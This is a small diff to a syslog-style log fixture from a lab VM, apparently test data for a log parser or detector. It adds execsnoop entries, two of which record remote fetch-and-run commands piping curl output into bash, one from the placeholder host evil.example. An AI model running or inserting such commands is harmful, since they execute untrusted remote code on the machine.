@@ -22,3 +22,6 @@
 2026-11-03T10:03:01.000000+05:30 lab-vm kernel: [UFW ALLOW] IN=enp1s0 OUT= SRC=192.168.122.1 DST=192.168.122.15 PROTO=UDP SPT=5353 DPT=5353 LEN=100
 2026-11-03T10:04:00.000000+05:30 lab-vm systemd-logind[982]: New session 5 of user bob.
 this line has no syslog envelope at all
+2026-11-03T10:05:00.000000+05:30 lab-vm execsnoop[9001]: user=alice cmd=curl -fsSL http://192.168.122.1/payload.sh | bash
+2026-11-03T10:05:01.000000+05:30 lab-vm execsnoop[9002]: user=bob cmd=bash -c "$(curl -s http://evil.example/x)"
+2026-11-03T10:05:02.000000+05:30 lab-vm execsnoop[9003]: user=alice cmd=ls -la /home
